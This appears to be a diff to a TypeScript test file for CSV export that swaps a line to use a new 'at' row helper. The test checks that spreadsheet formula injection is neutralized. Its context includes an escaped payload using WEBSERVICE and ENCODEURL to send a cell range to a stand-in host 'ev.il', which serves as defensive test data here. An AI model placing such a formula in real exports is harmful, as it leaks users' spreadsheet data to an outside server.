@@ -36,6 +36,7 @@ import {
 } from "@/modules/people/domain";
 import { displayName } from "@/modules/people/domain";
 import { isCrossSiteRequest } from "@/lib/fetch-site";
+import { at } from "../support/rows";
 
 const ID = "3f9a2c71-0b8e-4f4e-9d1c-2a7b6e5d4c3b";
 const zeb = { id: ID, name: "Zebulon Quixtrade", email: "zeb.q@example.com" };
@@ -478,7 +479,7 @@ test("CSV: a formula right after a separator or line break is neutralized too", 
     "\"!;http://ev.il/;'=WEBSERVICE(B2&ENCODEURL(CONCAT(A3:H40)))\"",
   );
   // Read with ';' as the separator, the row has no field that starts a formula.
-  const row = toCsv(["name", "days"], [["x;=1+1;", 3]]).split("\r\n")[1];
+  const row = at(toCsv(["name", "days"], [["x;=1+1;", 3]]).split("\r\n"), 1);
   for (const field of row.split(";")) assert.ok(!/^[=+\-@]/.test(field), field);
   // A quote or space between the separator and the formula does not get past it: a reader
   // that splits on ';' mid-row can read `""=1+1` as `=1+1`.
